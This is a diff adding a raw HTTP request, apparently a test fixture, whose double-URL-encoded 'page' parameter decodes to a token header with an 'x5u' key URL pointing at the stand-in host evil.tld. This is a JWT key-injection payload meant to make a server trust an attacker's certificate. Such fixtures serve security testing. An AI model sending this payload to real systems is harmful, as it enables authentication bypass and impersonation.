@@ -1,0 +1,4 @@
+GET /a?page=%257B%2522x5u%2522%253A%2522http%253A%252F%252Fevil.tld%252Fcert.pem%2522%252C%2522alg%2522%253A%2522RS256%2522%257D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
